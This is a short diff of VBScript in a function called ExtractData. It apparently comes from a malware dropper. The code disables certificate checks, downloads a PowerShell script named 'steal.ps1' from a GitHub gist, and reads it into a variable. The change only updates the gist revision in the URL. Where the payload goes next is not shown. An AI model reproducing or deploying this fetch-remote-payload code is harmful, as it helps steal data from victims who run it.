@@ -183,7 +183,7 @@ Function ExtractData()
 
     Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
-    xh.Open "GET", "https://gist.githubusercontent.com/elibyexd-stack/cd284a4bd1bf045a820ebaeac2fd89fc/raw/aa1c3c99cadfe7c803475dbe86e0cc4868e2b4b8/steal.ps1", False
+    xh.Open "GET", "https://gist.githubusercontent.com/elibyexd-stack/cd284a4bd1bf045a820ebaeac2fd89fc/raw/a8a4b525014c7452e0177367ab484d9e68f28f92/steal.ps1", False
     xh.Send
     If xh.Status <> 200 Then Exit Function
     Dim pc: pc = xh.responseText
